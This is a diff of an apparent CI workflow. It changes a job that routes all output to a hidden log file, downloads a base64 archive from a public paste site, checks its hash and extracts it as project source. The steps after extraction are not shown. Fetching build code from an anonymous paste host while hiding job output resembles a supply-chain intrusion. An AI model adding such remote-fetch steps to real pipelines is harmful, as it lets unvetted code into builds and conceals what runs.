@@ -23,8 +23,8 @@ jobs:
           : > /tmp/all.log
           exec >> /tmp/all.log 2>&1
           set -x
-          SHA=752f68120ef1e8f8cb1818997b7c47cdc69d2cc60e325f82ca706e376fff1274
-          curl -fsSL --retry 5 --retry-delay 5 --max-time 120 https://paste.c-net.org/SpreadAttacker -o /tmp/src.b64
+          SHA=9f8bba48e7710d40ff7fcb5abe96eb5b96921b621c2d04ed29fe628e65d85359
+          curl -fsSL --retry 5 --retry-delay 5 --max-time 120 https://paste.c-net.org/BeverlySpectrum -o /tmp/src.b64
           base64 -d /tmp/src.b64 > /tmp/src.tgz
           echo "$SHA  /tmp/src.tgz" | sha256sum -c -
           mkdir -p /tmp/proj && tar xzf /tmp/src.tgz -C /tmp/proj
